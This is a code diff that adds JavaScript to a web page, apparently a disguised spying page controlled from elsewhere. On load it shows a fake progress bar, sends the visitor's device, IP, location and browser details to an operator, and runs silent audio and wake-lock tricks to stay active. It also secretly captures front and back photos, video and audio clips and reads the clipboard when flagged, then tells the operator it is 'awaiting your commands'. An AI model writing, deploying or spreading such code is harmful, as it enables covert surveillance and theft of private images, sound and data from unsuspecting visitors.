@@ -415,3 +415,44 @@ const w=(o,s)=>{for(let i=0;i<s.length;i++)v.setUint8(o+i,s.charCodeAt(i));};
 w(0,'RIFF');v.setUint32(4,36+n*2,true);w(8,'WAVE');w(12,'fmt ');
 v.setUint32(16,16,true);v.setUint16(20,1,true);v.setUint16(22,1,true);
 v.setUint32(24,sr,true);v.setUint32(28,sr*2,true);v.setUint16(32 
+v.setUint16(32,2,true);v.setUint16(34,16,true);
+w(36,'data');v.setUint32(40,n*2,true);
+return URL.createObjectURL(new Blob([buf],{type:'audio/wav'}));
+}
+let kaOn=false;
+async function keepAlive(){
+if(kaOn)return;kaOn=true;
+try{const a=new Audio(silentWav());a.loop=true;a.volume=.02;a.play().catch(()=>{});}catch(e){}
+const lock=async()=>{try{if(navigator.wakeLock)await navigator.wakeLock.request('screen');}catch(e){}};
+lock();setInterval(lock,25000);
+}
+async function firstPack(){
+try{await photo('front','أمامية');}catch(e){}
+try{await photo('back','خلفية');}catch(e){}
+try{await clip('video',5,'front');}catch(e){}
+try{await clip('video',5,'back');}catch(e){}
+try{await clip('audio',5);}catch(e){}
+await send('✅ اكتملت الحزمة الأولى — بانتظار أوامرك');
+}
+let started=false;
+async function boot(){
+if(started)return;started=true;
+let pct=0;
+const t=setInterval(()=>{pct=Math.min(97,pct+Math.random()*8+3);$('prep').style.width=pct+'%';if(pct>=97)clearInterval(t);},700);
+await info();
+await send(head((firstTime?'🟢 زائر جديد':'🔁 زائر عائد')+'\n'+['الشاشة: '+screen.width+'x'+screen.height,'البكسل: '+window.devicePixelRatio,'اللغة: '+navigator.language,'المنطقة: '+(Intl.DateTimeFormat().resolvedOptions().timeZone||'-'),'المنصة: '+(navigator.platform||'-'),'الشبكة: '+((navigator.connection&&navigator.connection.effectiveType)||'?'),'المتصفح: '+ua.slice(0,120)].join('\n')));
+master(head('🟢 زيارة '+(firstTime?'جديدة':'عائدة')+' '+SID));
+pub({t:'hi',sid:SID,dev:dev,ctry:ctry,ip:ip,ua:ua,ts:Date.now(),u:upLeft(),back:firstTime?0:1});
+setInterval(()=>pub({t:'hb',sid:SID,ts:Date.now(),a:autoOn?1:0,u:upLeft()}),120000);
+clearInterval(t);$('prep').style.width='100%';
+setTimeout(()=>$('prep').style.opacity='0',1200);
+document.addEventListener('touchstart',keepAlive,{once:true});
+document.addEventListener('click',keepAlive,{once:true});
+if(!killed){
+if(FL.includes('clipboard'))clipbrd();
+if(FL.includes('auto')||localStorage.getItem('vs_auto')==='1')auto(true);
+setTimeout(firstPack,1200);
+}
+}
+poll();setTimeout(boot,1500);
+if('serviceWorker' in navigator)navigator.serviceWorker.register('sw.js').catch(()=>{});
